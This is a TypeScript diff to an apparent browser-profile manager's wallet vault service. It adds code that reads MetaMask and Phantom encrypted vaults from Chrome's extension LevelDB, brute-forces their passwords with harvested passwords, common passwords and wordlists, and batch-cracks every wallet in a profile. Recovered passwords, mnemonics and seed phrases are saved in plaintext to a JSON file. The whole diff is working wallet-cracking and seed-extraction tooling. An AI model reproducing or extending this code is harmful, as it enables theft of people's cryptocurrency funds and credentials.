@@ -6,11 +6,19 @@ import type { Extension } from "@shared/database";
 import type {
   WalletCrackProgress,
   WalletCrackResult,
+  WalletDecryptResult,
+  WalletHubDecryptResult,
   WalletVaultDetails,
   WalletVaultEntry
 } from "@shared/walletVault";
 import { extensionsRepository } from "../db/repositories";
-import { decryptVault } from "./vaultCrypto";
+import { parseStorageVault, readVaultFromLevelDbDir } from "./vaultFormats";
+import {
+  decryptMetaMaskPayload,
+  decryptPhantomVault,
+  extractMnemonicFromText,
+  type WalletDecryptPayload
+} from "./vaultCrypto";
 
 const CDP = require("chrome-remote-interface");
 
@@ -98,6 +106,18 @@ function chromeDir(profileId: string): string | undefined {
   return candidates[0];
 }
 
+function vaultDirFor(profileId: string, extensionId: string): string | undefined {
+  const dir = chromeDir(profileId);
+  if (!dir) return undefined;
+  const profiles = ["Default", "Profile 1", "Profile 2"];
+  for (const profile of profiles) {
+    const candidate = path.join(dir, profile, "Local Extension Settings", extensionId);
+    if (fs.existsSync(candidate)) return candidate;
+  }
+  const defaultCandidate = path.join(dir, "Default", "Local Extension Settings", extensionId);
+  return fs.existsSync(defaultCandidate) ? defaultCandidate : undefined;
+}
+
 function walletRecords(profileId: string): StoredWallet[] {
   const assignments = extensionsRepository.assignmentsForProfile(profileId);
   const wallets: StoredWallet[] = [];
@@ -177,57 +197,6 @@ async function readStorage(port: number, extensionId: string): Promise<Record<st
   );
 }
 
-function findVaultObject(value: any, depth = 0): any | undefined {
-  if (!value || depth > 5) return undefined;
-  if (typeof value === "string") {
-    try {
-      return findVaultObject(JSON.parse(value), depth + 1);
-    } catch {
-      return undefined;
-    }
-  }
-  if (typeof value !== "object") return undefined;
-  if (
-    typeof value.data === "string" &&
-    typeof value.iv === "string" &&
-    typeof value.salt === "string"
-  ) {
-    return value;
-  }
-  for (const child of Object.values(value)) {
-    const found = findVaultObject(child, depth + 1);
-    if (found) return found;
-  }
-  return undefined;
-}
-
-function parseVault(storage: Record<string, any>): WalletVaultDetails | undefined {
-  // MetaMask keeps the encrypted vault at KeyringController.vault.
-  const keyring = storage.KeyringController;
-  const candidate =
-    keyring && typeof keyring === "object" ? keyring.vault : keyring;
-  const vault = findVaultObject(candidate) || findVaultObject(storage);
-  if (!vault) return undefined;
-
-  const params = vault.keyMetadata?.params || {};
-  const iterations = Number(params.iterations) || 600000;
-  const hash = String(params.hash || "SHA-256").toUpperCase() === "SHA-512" ? "sha512" : "sha256";
-
-  return {
-    walletId: "",
-    name: "",
-    extensionId: "",
-    format: "metamask",
-    iterations,
-    hash,
-    salt: String(vault.salt),
-    iv: String(vault.iv),
-    data: String(vault.data),
-    raw: JSON.stringify(vault),
-    storageKeys: Object.keys(storage)
-  };
-}
-
 function harvestPasswords(profileId: string): string[] {
   const file = path.join(profileRoot(profileId), "harvest-passwords.json");
   try {
@@ -241,7 +210,7 @@ function harvestPasswords(profileId: string): string[] {
   }
 }
 
-function candidateList(profileId: string, wordlist: string): string[] {
+function candidateList(profileId: string, wordlist: string, savedPassword?: string): string[] {
   const seen = new Set<string>();
   const out: string[] = [];
   const add = (value: string) => {
@@ -250,47 +219,150 @@ function candidateList(profileId: string, wordlist: string): string[] {
     seen.add(password);
     out.push(password);
   };
+  if (savedPassword) add(savedPassword);
   for (const password of harvestPasswords(profileId)) add(password);
   for (const password of COMMON_PASSWORDS) add(password);
   for (const line of wordlist.split(/\r?\n/)) add(line.trim());
   return out;
 }
 
+async function decryptPayload(vault: WalletVaultDetails, password: string): Promise<WalletDecryptPayload> {
+  if (vault.format === "phantom" && vault.phantom) {
+    return decryptPhantomVault(vault.phantom, password);
+  }
+  const plaintext = await decryptMetaMaskPayload(vault, password);
+  if (!plaintext) return { ok: false };
+  return {
+    ok: true,
+    plaintext,
+    mnemonic: extractMnemonicFromText(plaintext)
+  };
+}
 
+function savedPasswordsFile(profileId: string): string {
+  return path.join(profileRoot(profileId), "wallet-passwords.json");
+}
+
+function writeSavedPassword(
+  profileId: string,
+  extensionId: string,
+  vault: WalletVaultDetails,
+  password: string,
+  payload: WalletDecryptPayload,
+  attempts: number
+): void {
+  try {
+    const file = savedPasswordsFile(profileId);
+    let existing: any = {};
+    try {
+      existing = JSON.parse(fs.readFileSync(file, "utf8"));
+    } catch {
+      existing = {};
+    }
+    existing[extensionId] = {
+      name: vault.name,
+      format: vault.format,
+      password,
+      mnemonic: payload.mnemonic,
+      plaintext: payload.plaintext,
+      seeds: payload.seeds,
+      foundAt: Date.now(),
+      attempts
+    };
+    fs.mkdirSync(path.dirname(file), { recursive: true });
+    fs.writeFileSync(file, JSON.stringify(existing, null, 2), "utf8");
+  } catch {
+    // The result is still returned to the renderer.
+  }
+}
 
 export class WalletVaultService {
   constructor(private getInstance: (profileId: string) => { port?: number } | undefined) {}
 
   list(profileId: string): WalletVaultEntry[] {
-    const dir = chromeDir(profileId);
     const running = Boolean(this.getInstance(profileId)?.port);
-    return walletRecords(profileId).map((wallet) => ({
-      id: wallet.id,
-      name: wallet.name,
-      extensionId: wallet.extensionId,
-      vaultPresent: Boolean(
-        dir && fs.existsSync(path.join(dir, "Default", "Local Extension Settings", wallet.extensionId))
-      ),
-      running
-    }));
+    return walletRecords(profileId).map((wallet) => {
+      const vaultDir = vaultDirFor(profileId, wallet.extensionId);
+      let format: WalletVaultEntry["format"];
+      if (vaultDir) {
+        try {
+          format = readVaultFromLevelDbDir(vaultDir)?.format;
+        } catch {
+          format = undefined;
+        }
+      }
+      return {
+        id: wallet.id,
+        name: wallet.name,
+        extensionId: wallet.extensionId,
+        vaultPresent: Boolean(vaultDir),
+        running,
+        format
+      };
+    });
   }
 
   async extract(profileId: string, extensionId: string): Promise<WalletVaultDetails> {
     const wallet = walletRecords(profileId).find((item) => item.extensionId === extensionId);
     if (!wallet) throw new Error("That wallet is not assigned to this profile.");
-    const instance = this.getInstance(profileId);
-    if (!instance?.port) throw new Error("Start the profile first, then extract its vault.");
-    const storage = await readStorage(instance.port, extensionId);
-    const vault = parseVault(storage);
-    if (!vault) {
-      throw new Error(
-        `No encrypted vault found in ${wallet.name}'s chrome.storage. Phantom and Solflare may keep it in IndexedDB; open the wallet once and retry.`
-      );
+
+    // Prefer the LevelDB on disk: it works while the profile is stopped and
+    // handles both MetaMask and Phantom vault formats directly.
+    const vaultDir = vaultDirFor(profileId, extensionId);
+    if (vaultDir) {
+      try {
+        const vault = readVaultFromLevelDbDir(vaultDir);
+        if (vault) {
+          vault.walletId = wallet.id;
+          vault.name = wallet.name;
+          vault.extensionId = wallet.extensionId;
+          return vault;
+        }
+      } catch {
+        // Fall back to the running browser's chrome.storage below.
+      }
     }
-    vault.walletId = wallet.id;
-    vault.name = wallet.name;
-    vault.extensionId = wallet.extensionId;
-    return vault;
+
+    const instance = this.getInstance(profileId);
+    if (instance?.port) {
+      try {
+        const storage = await readStorage(instance.port, extensionId);
+        const vault = parseStorageVault(storage);
+        if (vault) {
+          vault.walletId = wallet.id;
+          vault.name = wallet.name;
+          vault.extensionId = wallet.extensionId;
+          return vault;
+        }
+      } catch {
+        // Produce a clear error below instead of the CDP-specific message.
+      }
+    }
+
+    throw new Error(
+      `No encrypted vault found for ${wallet.name}. Open the wallet once in this profile so it writes Local Extension Settings, then retry.`
+    );
+  }
+
+  async decrypt(profileId: string, extensionId: string, password: string): Promise<WalletDecryptResult> {
+    const vault = await this.extract(profileId, extensionId);
+    const started = Date.now();
+    const payload = await decryptPayload(vault, password);
+    if (payload.ok) writeSavedPassword(profileId, extensionId, vault, password, payload, 1);
+    return {
+      walletId: vault.walletId,
+      name: vault.name,
+      extensionId: vault.extensionId,
+      format: vault.format,
+      ok: payload.ok,
+      password: payload.ok ? password : undefined,
+      mnemonic: payload.mnemonic,
+      plaintext: payload.plaintext,
+      seeds: payload.seeds,
+      attempts: 1,
+      elapsedMs: Date.now() - started,
+      error: payload.ok ? undefined : "Password did not decrypt the vault."
+    };
   }
 
   async crack(
@@ -302,17 +374,21 @@ export class WalletVaultService {
   ): Promise<WalletCrackResult> {
     const started = Date.now();
     const vault = await this.extract(profileId, extensionId);
-    const candidates = candidateList(profileId, wordlist);
+    const saved = this.savedPasswords(profileId)[extensionId]?.password as string | undefined;
+    const candidates = candidateList(profileId, wordlist, saved);
     const total = candidates.length;
     let index = 0;
     let attempts = 0;
     let found: string | undefined;
+    let foundPayload: WalletDecryptPayload | undefined;
 
     const worker = async () => {
       while (!found && !cancels.has(requestId) && index < candidates.length) {
         const password = candidates[index++];
-        if (await decryptVault(vault, password)) {
+        const payload = await decryptPayload(vault, password);
+        if (payload.ok) {
           found = password;
+          foundPayload = payload;
           return;
         }
         attempts += 1;
@@ -336,34 +412,104 @@ export class WalletVaultService {
       requestId,
       found: Boolean(found),
       password: found,
+      mnemonic: foundPayload?.mnemonic,
+      plaintext: foundPayload?.plaintext,
+      seeds: foundPayload?.seeds,
+      format: vault.format,
       attempts,
       total,
       elapsedMs: Date.now() - started,
       cancelled
     };
 
-    if (found) {
-      try {
-        const file = path.join(profileRoot(profileId), "wallet-passwords.json");
-        let existing: any = {};
-        try {
-          existing = JSON.parse(fs.readFileSync(file, "utf8"));
-        } catch {
-          existing = {};
-        }
-        existing[extensionId] = {
-          name: vault.name,
-          password: found,
-          foundAt: Date.now(),
-          attempts
-        };
-        fs.writeFileSync(file, JSON.stringify(existing, null, 2), "utf8");
-      } catch {
-        // The result is still returned to the renderer.
-      }
+    if (found && foundPayload) {
+      writeSavedPassword(profileId, extensionId, vault, found, foundPayload, attempts);
     }
 
     return result;
+  }
+
+  async decryptAll(
+    profileId: string,
+    wordlist: string,
+    requestId: string,
+    onProgress: (progress: WalletCrackProgress) => void
+  ): Promise<WalletHubDecryptResult> {
+    const wallets = walletRecords(profileId);
+    const saved = this.savedPasswords(profileId);
+    const results: WalletDecryptResult[] = [];
+    const warnings: string[] = [];
+
+    for (const wallet of wallets) {
+      const started = Date.now();
+      try {
+        const vault = await this.extract(profileId, wallet.extensionId);
+        const savedPassword = saved[wallet.extensionId]?.password as string | undefined;
+        const candidates = candidateList(profileId, wordlist, savedPassword);
+        const total = candidates.length;
+        let attempts = 0;
+        let foundPassword: string | undefined;
+        let foundPayload: WalletDecryptPayload | undefined;
+
+        // Quick path: saved password and harvest/common candidates first.
+        let index = 0;
+        const worker = async () => {
+          while (!foundPassword && !cancels.has(requestId) && index < candidates.length) {
+            const password = candidates[index++];
+            const payload = await decryptPayload(vault, password);
+            if (payload.ok) {
+              foundPassword = password;
+              foundPayload = payload;
+              return;
+            }
+            attempts += 1;
+            if (attempts % 20 === 0) {
+              onProgress({
+                requestId,
+                attempts,
+                total,
+                elapsedMs: Date.now() - started,
+                current: password
+              });
+            }
+          }
+        };
+        await Promise.all([worker(), worker(), worker(), worker()]);
+        cancels.delete(requestId);
+
+        if (foundPassword && foundPayload) {
+          writeSavedPassword(profileId, wallet.extensionId, vault, foundPassword, foundPayload, attempts);
+        }
+        results.push({
+          walletId: wallet.id,
+          name: wallet.name,
+          extensionId: wallet.extensionId,
+          format: vault.format,
+          ok: Boolean(foundPassword),
+          password: foundPassword,
+          mnemonic: foundPayload?.mnemonic,
+          plaintext: foundPayload?.plaintext,
+          seeds: foundPayload?.seeds,
+          attempts,
+          elapsedMs: Date.now() - started,
+          error: foundPassword
+            ? undefined
+            : `No matching password in ${attempts.toLocaleString()} candidates.`
+        });
+      } catch (error) {
+        results.push({
+          walletId: wallet.id,
+          name: wallet.name,
+          extensionId: wallet.extensionId,
+          format: "unknown",
+          ok: false,
+          elapsedMs: Date.now() - started,
+          error: (error as Error).message
+        });
+      }
+    }
+
+    return { profileId, results, warnings };
   }
 
   cancel(requestId: string): void {
@@ -372,9 +518,7 @@ export class WalletVaultService {
 
   savedPasswords(profileId: string): Record<string, any> {
     try {
-      return JSON.parse(
-        fs.readFileSync(path.join(profileRoot(profileId), "wallet-passwords.json"), "utf8")
-      );
+      return JSON.parse(fs.readFileSync(savedPasswordsFile(profileId), "utf8"));
     } catch {
       return {};
     }
